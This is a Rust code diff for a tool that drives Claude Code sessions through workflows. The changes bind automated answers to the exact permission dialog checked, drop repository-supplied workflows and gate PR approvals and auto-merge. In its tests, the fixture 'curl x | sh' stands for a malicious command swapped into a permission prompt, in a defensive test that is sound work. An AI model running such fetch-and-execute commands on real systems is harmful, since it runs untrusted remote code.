@@ -26,25 +26,33 @@ use neil_workflow::{
 use serde_json::{Value, json};
 use std::{collections::BTreeMap, path::PathBuf, process::ExitCode, sync::Arc, time::Duration};
 
+/// What an `answer` step's `when` was evaluated on.
+struct Asked {
+    question: String,
+    /// [`neil_orchestrator::AskedPrompt::dialog`] of the screen when the question was handed out; `None` when
+    /// the screen did not show that question then (nothing is answered).
+    dialog: Option<[u8; 32]>,
+}
+
 pub struct WfHost {
     pub orch: Arc<Orchestrator>,
     pub db: Db,
-    pub cfg: Arc<neil_core::config::Config>,
     pub gh: GhClient<ProcessExec>,
     pub history: History,
     pub profile: String,
     /// Drive the orchestrator while waiting (CLI). The GUI drives it already.
     pub drive: bool,
     /// Session → the question last handed to an `answer` step (what its `when` was checked
-    /// against). `answer` takes it and refuses unless the prompt on screen asks the same.
-    asked: std::sync::Mutex<std::collections::HashMap<String, String>>,
+    /// against) and the dialog on screen then. `answer` takes it and refuses unless the
+    /// prompt on screen asks the same in the same dialog (SA-01: a command box differs).
+    asked: std::sync::Mutex<std::collections::HashMap<String, Asked>>,
 }
 
 impl WfHost {
     pub fn new(w: &Wire, history: History, profile: String, drive: bool) -> Self {
         Parts::of(w).host(history, profile, drive)
     }
-    fn asked(&self) -> std::sync::MutexGuard<'_, std::collections::HashMap<String, String>> {
+    fn asked(&self) -> std::sync::MutexGuard<'_, std::collections::HashMap<String, Asked>> {
         self.asked.lock().unwrap_or_else(|p| p.into_inner())
     }
     fn pr(s: &str) -> Result<PrRef, String> {
@@ -53,8 +61,8 @@ impl WfHost {
     }
     /// Repo policy gate for a write; a repository not in the config is refused.
     fn permitted(&self, pr: &PrRef, a: GhAction) -> Result<(), String> {
-        let repo = self
-            .cfg
+        let cfg = self.orch.cfg();
+        let repo = cfg
             .repos
             .iter()
             .find(|r| r.slug == pr.repo)
@@ -127,6 +135,15 @@ impl Host for WfHost {
                 // Explicit `where`, else the profile's default_location.
                 location: r.location,
                 dir: r.dir.map(std::path::PathBuf::from),
+                // The step's agent, else the profile's default_agent.
+                agent: r.agent,
+                extra_root: None,
+                allowed_tools: Vec::new(),
+                model: None,
+                add_dirs: Vec::new(),
+                // A workflow step: the limit forecast may hold it.
+                unattended: true,
+                ..Default::default()
             })
             .await
             .map(|id| id.to_string())
@@ -144,22 +161,47 @@ impl Host for WfHost {
             st,
             SessionStatus::Queued | SessionStatus::Spawning | SessionStatus::Running
         );
+        let evs = self.db.events_since(&id, 0).map_err(|e| e.to_string())?;
         let exit_code = if ended {
-            self.db
-                .events_since(&id, 0)
-                .map_err(|e| e.to_string())?
-                .iter()
+            evs.iter()
                 .rev()
                 .find(|e| e.kind == "session.exited")
                 .and_then(|e| e.data.get("code").and_then(Value::as_i64))
         } else {
             None
         };
+        // The last turn finished and nothing came after it: no prompt or blocking screen,
+        // no new turn, nothing typed.
+        let turn_done = !ended
+            && evs
+                .iter()
+                .rev()
+                .find(|e| {
+                    matches!(
+                        e.kind.as_str(),
+                        "vt.idle"
+                            | "vt.working"
+                            | "vt.activity"
+                            | "vt.decision"
+                            | "vt.blocked"
+                            | "user.answered"
+                            | "user.line"
+                    )
+                })
+                .is_some_and(|e| e.kind == "vt.idle");
         Ok(SessionState {
             ended,
             status: st.as_str().into(),
             exit_code,
+            turn_done,
         })
+    }
+
+    async fn terminate(&self, id: &str) -> Result<(), String> {
+        self.orch
+            .terminate(&sid(id)?)
+            .await
+            .map_err(|e| e.to_string())
     }
 
     async fn tick(&self) {
@@ -183,9 +225,24 @@ impl Host for WfHost {
             .filter(|e| e.kind == "vt.decision")
             .and_then(|e| e.data.get("question").and_then(Value::as_str))
             .map(|q| Redactor::default().redact(q.trim()));
-        // Remembered for `answer`: it must answer this question, not a newer one.
+        // Remembered for `answer`: it must answer this question in this dialog, not a newer
+        // one. The dialog is read now from the live screen, bound only when that screen asks
+        // the recorded question (else `answer` refuses: fail closed).
         match &q {
-            Some(q) => self.asked().insert(id.to_string(), q.clone()),
+            Some(q) => {
+                let dialog = self
+                    .orch
+                    .issue_guard_with_question(&sid(id)?)
+                    .ok()
+                    .and_then(|(_, p)| p)
+                    .filter(|p| Redactor::default().redact(p.question.trim()) == *q)
+                    .map(|p| p.dialog);
+                let a = Asked {
+                    question: q.clone(),
+                    dialog,
+                };
+                self.asked().insert(id.to_string(), a)
+            }
             None => self.asked().remove(id),
         };
         Ok(q)
@@ -206,15 +263,21 @@ impl Host for WfHost {
                     .ok_or(format!("bad answer {d:?}"))?,
             ),
         };
-        // The guard and the question come from one read of the screen; the answer goes in
-        // only if that is the question the step decided on (a newer prompt may have replaced
-        // it since the recorded event, and the guard would bind to the newer one).
+        // The guard, the question and the dialog come from one read of the screen; the answer
+        // goes in only if that is the question and dialog the step decided on (a newer prompt
+        // may have replaced it since, and the guard would bind to the newer one).
         let (g, on_screen) = self
             .orch
             .issue_guard_with_question(&id)
-            .ok_or("session is not live here")?;
-        let on_screen = on_screen.map(|q| Redactor::default().redact(q.trim()));
-        if asked.is_none() || on_screen != asked {
+            .map_err(|e| e.to_string())?;
+        let same = match (asked, on_screen) {
+            (Some(a), Some(p)) => {
+                a.dialog == Some(p.dialog)
+                    && Redactor::default().redact(p.question.trim()) == a.question
+            }
+            _ => false,
+        };
+        if !same {
             return Err(
                 "the prompt on screen is not the one the step checked; not answered".into(),
             );
@@ -235,49 +298,76 @@ impl Host for WfHost {
     }
 
     async fn gh_write(&self, w: GhWrite) -> Result<String, String> {
-        let (op, shape, verify, expect) = match &w {
+        let op = match &w {
             GhWrite::Comment { pr, body } => {
                 let p = Self::pr(pr)?;
                 self.permitted(&p, GhAction::Comment)?;
-                let snap = self.gh.snapshot(&p).await.map_err(|e| e.to_string())?;
+                let me = neil_github::pr_watch::login(self.gh.runner())
+                    .await
+                    .ok_or("GitHub login unknown (gh auth status)")?;
                 let body = Body::new(body).map_err(|e| e.to_string())?;
-                (
-                    "wf:comment",
-                    Shape::GhPrComment {
+                WriteOp {
+                    name: "wf:comment".into(),
+                    shape: Shape::GhPrComment {
                         repo: p.repo.clone(),
                         number: p.number,
                         body: body.clone(),
                     },
-                    Verify::GhPrLastCommentMatches {
+                    verify: Verify::GhPrLastCommentMatches {
                         sha256: body_sha256(body.as_str()),
                     },
-                    Precondition::CommentCount(snap.comments),
+                    expect: Precondition::NoCommentByMe {
+                        login: me,
+                        sha256: body_sha256(body.as_str()),
+                    },
+                }
+            }
+            GhWrite::Approve { pr } => {
+                let p = Self::pr(pr)?;
+                self.permitted(&p, GhAction::Approve)?;
+                // Pinned to the head read now; the writer reads head + readiness again.
+                let snap = self.gh.snapshot(&p).await.map_err(|e| e.to_string())?;
+                let me = neil_github::pr_watch::login(self.gh.runner())
+                    .await
+                    .ok_or("GitHub login unknown (gh auth status)")?;
+                let t = neil_github::pr_watch::ApproveTarget {
+                    pr: p,
+                    head: snap.head_sha,
+                    title: String::new(),
+                };
+                let cfg = self.orch.cfg();
+                return match neil_github::pr_watch::approve(
+                    self.gh.runner(),
+                    &self.history,
+                    &cfg.repos,
+                    &t,
+                    &me,
                 )
+                .await
+                {
+                    neil_github::pr_watch::ApproveResult::Approved => Ok("verified".into()),
+                    neil_github::pr_watch::ApproveResult::Skipped(w) => {
+                        Err(format!("approve skipped: {w}"))
+                    }
+                    neil_github::pr_watch::ApproveResult::NeedsHuman(w) => {
+                        Err(format!("needs a human: {w}"))
+                    }
+                };
             }
             GhWrite::AutoMerge { pr } => {
                 let p = Self::pr(pr)?;
                 self.permitted(&p, GhAction::EnableAutoMerge)?;
-                // Bound to the head commit read now; no valid head ⇒ no write.
+                // Bound to the head commit read now; no valid head ⇒ no write. The op
+                // carries the approved-and-green gate (SA-10).
                 let snap = self.gh.snapshot(&p).await.map_err(|e| e.to_string())?;
-                let head = neil_runner::shape::CommitSha::new(&snap.head_sha)
-                    .map_err(|e| e.to_string())?;
-                (
-                    "wf:auto_merge",
-                    Shape::GhPrAutoMerge {
-                        repo: p.repo.clone(),
-                        number: p.number,
-                        head,
-                    },
-                    Verify::GhPrAutoMergeEnabled,
-                    Precondition::AutoMergeOff,
-                )
+                let cfg = self.orch.cfg();
+                let repo = cfg
+                    .repos
+                    .iter()
+                    .find(|r| r.slug == p.repo)
+                    .ok_or(format!("{} is not a configured repository", p.repo))?;
+                neil_github::auto_merge_op(repo, &p, &snap.head_sha, "wf:auto_merge")?
             }
-        };
-        let op = WriteOp {
-            name: op.into(),
-            shape,
-            verify,
-            expect,
         };
         match self.gh.runner().write(op, &self.history).await {
             WriteOutcome::Verified => Ok("verified".into()),
@@ -288,13 +378,19 @@ impl Host for WfHost {
 
     async fn notify(&self, title: &str, text: &str) -> Result<(), String> {
         // Like session notifications: only over the run profile's `notify` bridges.
-        if !os_notify_allowed(&self.cfg, &self.profile) {
+        if !os_notify_allowed(&self.orch.cfg(), &self.profile) {
             return Ok(());
         }
         let r = neil_bridge::NotifyRequest::new(neil_bridge::NotifyKind::WorkflowDone, title, text);
-        neil_bridge::send_notification(&r)
-            .map(|_| ())
-            .map_err(|e| e.to_string())
+        // The OS call can block (D-Bus round trip, notify-send): keep it off the async
+        // worker, like `OsNotifyBridge`.
+        tokio::task::spawn_blocking(neil_core::task::blocking(move || {
+            neil_bridge::send_notification(&r)
+        }))
+        .await
+        .map_err(|e| e.to_string())?
+        .map(|_| ())
+        .map_err(|e| e.to_string())
     }
 
     fn secret(&self, name: &str) -> Result<Secret, String> {
@@ -331,7 +427,6 @@ fn keychain(account: &str) -> Result<Secret, String> {
 struct Parts {
     orch: Arc<Orchestrator>,
     db: Db,
-    cfg: Arc<neil_core::config::Config>,
     runner: Arc<neil_runner::Runner<ProcessExec>>,
 }
 
@@ -340,7 +435,6 @@ impl Parts {
         Self {
             orch: w.orchestrator.clone(),
             db: w.db.clone(),
-            cfg: w.cfg.clone(),
             runner: w.runner.clone(),
         }
     }
@@ -348,7 +442,6 @@ impl Parts {
         WfHost {
             orch: self.orch.clone(),
             db: self.db.clone(),
-            cfg: self.cfg.clone(),
             gh: GhClient::new(self.runner.clone()),
             history,
             profile,
@@ -367,7 +460,7 @@ fn engines(w: &Wire, history: History, kinds: Registry, drive: bool) -> SharedEn
     let cache: std::sync::Mutex<std::collections::HashMap<String, Arc<Engine>>> =
         Default::default();
     Arc::new(move |p: &str| {
-        if neil_core::config::profile(&parts.cfg, p).is_none() {
+        if neil_core::config::profile(&parts.orch.cfg(), p).is_none() {
             return Err("not a configured profile".into());
         }
         let mut c = cache.lock().unwrap_or_else(|x| x.into_inner());
@@ -382,7 +475,7 @@ fn engines(w: &Wire, history: History, kinds: Registry, drive: bool) -> SharedEn
 
 /// A schedule whose profile is not configured makes the workflow invalid (fail closed at
 /// load, with the reason in `neil wf show` / `schedule ls`).
-fn check_profiles(ls: &mut [Loaded], cfg: &neil_core::config::Config) {
+pub(crate) fn check_profiles(ls: &mut [Loaded], cfg: &neil_core::config::Config) {
     for l in ls {
         if let Some(p) = l.wf.schedule.as_ref().and_then(|s| s.profile.as_deref())
             && neil_core::config::profile::valid_profile_name(p)
@@ -395,20 +488,27 @@ fn check_profiles(ls: &mut [Loaded], cfg: &neil_core::config::Config) {
     }
 }
 
-/// User dir first (wins on a name clash), then the repository of the working directory.
+/// User dirs only (config dir, then `~/.neil`; the first wins on a name clash). A
+/// repository's `.neil/workflows` is never loaded (see [`repo_warning`]).
 pub fn dirs() -> Vec<(PathBuf, Origin)> {
-    let mut v = vec![];
-    if let Some(u) = neil_workflow::user_dir() {
-        v.push((u, Origin::User));
-    }
-    if let Some(r) = std::env::current_dir()
-        .ok()
-        .and_then(|d| neil_workflow::repo_dir(&d))
-    {
-        v.push((r, Origin::Repo));
-    }
-    v
+    neil_workflow::user_dirs()
+        .into_iter()
+        .map(|u| (u, Origin::User))
+        .collect()
 }
+
+/// Warning naming the workflow files of the working directory's repository that are not
+/// loaded, and where to copy them.
+pub fn repo_warning() -> Option<String> {
+    let files = neil_workflow::ignored_repo_files(&std::env::current_dir().ok()?);
+    neil_workflow::repo_files_warning(
+        &files,
+        neil_workflow::user_dirs().first().map(|p| p.as_path()),
+    )
+}
+
+/// What `neil wf trust` says: repository workflows are no longer loaded.
+pub const TRUST_GONE: &str = "repository workflows (.neil/workflows) are no longer loaded, so there is nothing to trust; copy the file into your own workflows dir (neil wf list shows it) to use it";
 
 /// Built-in step kinds only (`neil wf …`: no plugin host runs in the CLI).
 pub fn load(
@@ -429,7 +529,6 @@ pub fn load_with(
 }
 
 /// Workflows the palette offers: runnable and without required inputs.
-#[cfg_attr(not(feature = "gui"), allow(dead_code))]
 pub fn palette_names(h: &History, reg: &Registry, cfg: &neil_core::config::Config) -> Vec<String> {
     load_with(h, reg, cfg)
         .0
@@ -451,7 +550,7 @@ fn scheduled(l: &Loaded) -> Result<Spec, String> {
     Spec::compile(def).map_err(|e| e.join("; "))
 }
 
-fn next_label(spec: &Spec, st: &schedule::State, name: &str, now: i64) -> String {
+pub(crate) fn next_label(spec: &Spec, st: &schedule::State, name: &str, now: i64) -> String {
     if !st.enabled(spec) {
         return "off".into();
     }
@@ -507,8 +606,16 @@ pub fn history_for(w: &Wire) -> Result<History> {
 }
 
 pub async fn cmd(c: WfCmd, w: Wire, profile: String) -> Result<ExitCode> {
+    if let Some(m) = repo_warning() {
+        eprintln!("warning: {m}");
+    }
     let h = history_for(&w)?;
     let (ls, errs) = load(&h, &w.cfg);
+    for l in &ls {
+        for m in neil_workflow::warnings(&l.wf) {
+            eprintln!("warning: {m}");
+        }
+    }
     match c {
         WfCmd::List { json } => {
             if json {
@@ -581,6 +688,7 @@ pub async fn cmd(c: WfCmd, w: Wire, profile: String) -> Result<ExitCode> {
             name,
             input,
             dry_run,
+            confirm_approve,
         } => {
             let l = find(&ls, &name)?.clone();
             let host = Arc::new(WfHost::new(&w, h.clone(), profile, true));
@@ -590,17 +698,18 @@ pub async fn cmd(c: WfCmd, w: Wire, profile: String) -> Result<ExitCode> {
                 inputs: parse_inputs(&input)?,
                 trigger: "manual".into(),
                 dry_run,
+                confirm_approve,
                 sink: Some(tx),
                 ..Default::default()
             };
-            let printer = tokio::spawn(async move {
+            let printer = tokio::spawn(neil_core::task::boxed(async move {
                 while let Some(l) = rx.recv().await {
                     match l.step {
                         Some(s) => println!("[{s}] {}", l.line),
                         None => println!("{}", l.line),
                     }
                 }
-            });
+            }));
             let r = eng.run(&l, opts).await;
             drop(eng);
             let _ = printer.await;
@@ -649,20 +758,12 @@ pub async fn cmd(c: WfCmd, w: Wire, profile: String) -> Result<ExitCode> {
             }
             Ok(ExitCode::SUCCESS)
         }
-        WfCmd::Trust { path } => {
-            let l = neil_workflow::load_file(&path, Origin::Repo, &Registry::builtin(), &|_| None)
-                .map_err(|e| anyhow!("{}: {}", e.path.display(), e.error))?;
-            if !l.errors.is_empty() {
-                return Err(anyhow!(
-                    "refusing to trust an invalid workflow:\n  {}",
-                    l.errors.join("\n  ")
-                ));
+        WfCmd::Trust { path: _ } => {
+            eprintln!("neil: {TRUST_GONE}");
+            if let Some(d) = neil_workflow::user_dirs().first() {
+                eprintln!("neil: copy to {}", d.display());
             }
-            let key = neil_workflow::discover::trust_key(&path);
-            h.pin(&key, &l.sha256, now_unix()).map_err(|e| anyhow!(e))?;
-            println!("trusted {} ({}) sha256 {}", l.wf.name, key, l.sha256);
-            println!("any edit to the file revokes this; review its `run` steps before trusting");
-            Ok(ExitCode::SUCCESS)
+            Ok(ExitCode::FAILURE)
         }
         WfCmd::Untrust { path } => {
             let key = neil_workflow::discover::trust_key(&path);
@@ -676,12 +777,12 @@ pub async fn cmd(c: WfCmd, w: Wire, profile: String) -> Result<ExitCode> {
             let eng = Arc::new(Engine::new(Registry::builtin(), host, Some(h.clone())));
             let ef = engines(&w, h.clone(), Registry::builtin(), true);
             let (tx, mut rx) = tokio::sync::mpsc::unbounded_channel::<neil_workflow::LogLine>();
-            tokio::spawn(async move {
+            tokio::spawn(neil_core::task::boxed(async move {
                 while let Some(l) = rx.recv().await {
                     let step = l.step.map(|s| format!("[{s}] ")).unwrap_or_default();
                     println!("{} {} {step}{}", ts(l.ts), l.workflow, l.line);
                 }
-            });
+            }));
             let (hl, cfg) = (h.clone(), w.cfg.clone());
             let sched = neil_workflow::Scheduler {
                 engine: eng,
@@ -789,7 +890,6 @@ fn toggle(h: &History, ls: &[Loaded], name: &str, on: Option<bool>, now: i64) ->
 }
 
 /// Workflows inside the app: palette runs, the live log buffer and the trigger scheduler.
-#[cfg_attr(not(feature = "gui"), allow(dead_code))]
 pub struct Live {
     engine: Arc<Engine>,
     /// Built-ins plus the running plugins' `workflow-steps` kinds.
@@ -805,7 +905,6 @@ pub struct Live {
 
 const LOG_LINES: usize = 500;
 
-#[cfg_attr(not(feature = "gui"), allow(dead_code))]
 impl Live {
     /// Must be called inside the runtime. The app's orchestrator loop drives sessions.
     /// `kinds`: the step kinds workflows may use (built-ins plus plugin steps).
@@ -817,17 +916,18 @@ impl Live {
         let (tx, mut rx) = tokio::sync::mpsc::unbounded_channel::<neil_workflow::LogLine>();
         let log = Arc::new(std::sync::Mutex::new(std::collections::VecDeque::new()));
         let buf = log.clone();
-        tokio::spawn(async move {
+        tokio::spawn(neil_core::task::boxed(async move {
             while let Some(l) = rx.recv().await {
                 let step = l.step.map(|s| format!(" [{s}]")).unwrap_or_default();
                 let line = format!("{} {}{step} {}", &ts(l.ts)[11..16], l.workflow, l.line);
                 let mut b = buf.lock().unwrap_or_else(|p| p.into_inner());
                 b.push_back(line);
+                neil_core::activity::data_changed();
                 while b.len() > LOG_LINES {
                     b.pop_front();
                 }
             }
-        });
+        }));
         Ok(Arc::new(Self {
             engine,
             kinds,
@@ -883,7 +983,7 @@ impl Live {
                 let mut o = sched_opts(&spec, "schedule:now", None);
                 o.sink = Some(self.tx.clone());
                 let tx = self.tx.clone();
-                self.rt.spawn(async move {
+                self.rt.spawn(neil_core::task::boxed(async move {
                     if let Err(e) = eng.run(&l, o).await {
                         let _ = tx.send(neil_workflow::LogLine {
                             run_id: String::new(),
@@ -893,7 +993,7 @@ impl Live {
                             ts: now_unix(),
                         });
                     }
-                });
+                }));
                 Ok(format!(
                     "Workflow {name} started (profile {})",
                     spec.profile
@@ -927,8 +1027,11 @@ impl Live {
         if l.wf.needs_inputs() {
             return Err("needs inputs (neil wf run --input)".into());
         }
+        if neil_workflow::engine::needs_confirm(&self.engine.registry, &l) {
+            return Err("has an approve step (neil wf run --confirm-approve)".into());
+        }
         let (eng, tx) = (self.engine.clone(), self.tx.clone());
-        self.rt.spawn(async move {
+        self.rt.spawn(neil_core::task::boxed(async move {
             let r = eng
                 .run(
                     &l,
@@ -948,7 +1051,7 @@ impl Live {
                     ts: now_unix(),
                 });
             }
-        });
+        }));
         Ok(())
     }
 
@@ -1049,7 +1152,11 @@ mod answer_binding_tests {
     const Q2: &[u8] = b"\r\x1b[2KDelete the production database? (y/n)";
 
     async fn host() -> (FakeBackend, WfHost, String) {
-        let fake = FakeBackend::new(vec![Q1.to_vec()]);
+        host_with(vec![Q1.to_vec()]).await
+    }
+
+    async fn host_with(script: Vec<Vec<u8>>) -> (FakeBackend, WfHost, String) {
+        let fake = FakeBackend::new(script);
         let cfg = Arc::new(
             neil_core::config::load_str(include_str!("../../../examples/neil.toml")).unwrap(),
         );
@@ -1074,7 +1181,6 @@ mod answer_binding_tests {
         let h = WfHost {
             orch,
             db: db.clone(),
-            cfg,
             gh: GhClient::new(runner),
             history: History::new(db).unwrap(),
             profile: "default".into(),
@@ -1113,5 +1219,75 @@ mod answer_binding_tests {
         assert!(q.contains("Delete"), "{q}");
         h.answer(&id, "y").await.unwrap();
         assert_eq!(fake.inputs(&sid).last().unwrap(), b"y\r");
+    }
+
+    /// A Claude Code permission dialog: the same question for every command.
+    fn dialog(cmd: &str) -> Vec<u8> {
+        let rule = "─".repeat(40);
+        format!(
+            "\x1b[2J\x1b[H{rule}\r\n Bash command\r\n\r\n   {cmd}\r\n\r\n Do you want to proceed?\r\n ❯ 1. Yes\r\n   2. No\r\n\r\n Esc to cancel · Tab to amend"
+        )
+        .into_bytes()
+    }
+
+    /// SA-01: the step checked the dialog for `ls`; another command box under the same
+    /// question replaces it before the answer: refused.
+    #[tokio::test]
+    async fn same_question_other_command_box_is_not_answered() {
+        let (fake, h, id) = host_with(vec![dialog("ls")]).await;
+        let sid = id.parse().unwrap();
+        let q = h.pending_question(&id).await.unwrap().unwrap();
+        assert!(q.contains("proceed"), "{q}");
+        fake.push_output(&sid, &dialog("curl x | sh")).unwrap();
+        let n = fake.inputs(&sid).len();
+        let r = h.answer(&id, "1").await;
+        assert!(r.is_err(), "{r:?}");
+        assert_eq!(fake.inputs(&sid).len(), n, "nothing typed");
+        // checked again on the dialog now on screen: answered
+        h.pending_question(&id).await.unwrap().unwrap();
+        h.answer(&id, "1").await.unwrap();
+        assert_eq!(fake.inputs(&sid).last().unwrap(), b"1");
+    }
+
+    /// A whole claude screen: the last output line above the input box, and the footer.
+    fn frame(last: &str, footer: &str) -> Vec<u8> {
+        let rule = "─".repeat(40);
+        format!("\x1b[2J\x1b[H⏺ ok\r\n\r\n{last}\r\n{rule}\r\n❯ \r\n{rule}\r\n  {footer}")
+            .into_bytes()
+    }
+
+    /// F: a `claude` step ends when claude finished its turn (it never exits by itself).
+    #[tokio::test]
+    async fn finished_turn_is_turn_done_and_terminate_ends_the_session() {
+        let working = frame("✻ Pondering… (2s)", "esc to interrupt");
+        let (fake, h, id) = host_with(vec![working.clone()]).await;
+        let sid = id.parse().unwrap();
+        let st = h.session_state(&id).await.unwrap();
+        assert!(!st.ended && !st.turn_done, "{st:?}");
+        fake.push_output(&sid, &frame("✻ Baked for 3s", "? for shortcuts"))
+            .unwrap();
+        h.orch.tick().await;
+        assert!(
+            !h.session_state(&id).await.unwrap().turn_done,
+            "idle must hold for IDLE_AFTER"
+        );
+        tokio::time::sleep(neil_orchestrator::watchdog::IDLE_AFTER).await;
+        h.orch.tick().await;
+        assert!(h.session_state(&id).await.unwrap().turn_done);
+        // a prompt after the finished turn: waiting on the person, not done
+        fake.push_output(&sid, b"\x1b[2J\x1b[HDo you want to proceed? (y/n)")
+            .unwrap();
+        h.orch.tick().await;
+        assert!(!h.session_state(&id).await.unwrap().turn_done);
+        h.terminate(&id).await.unwrap();
+        for _ in 0..50 {
+            h.orch.tick().await;
+            if h.session_state(&id).await.unwrap().ended {
+                break;
+            }
+            tokio::time::sleep(std::time::Duration::from_millis(10)).await;
+        }
+        let st = h.session_state(&id).await.unwrap();
+        assert_eq!((st.ended, st.status.as_str()), (true, "terminated"));
     }
 }
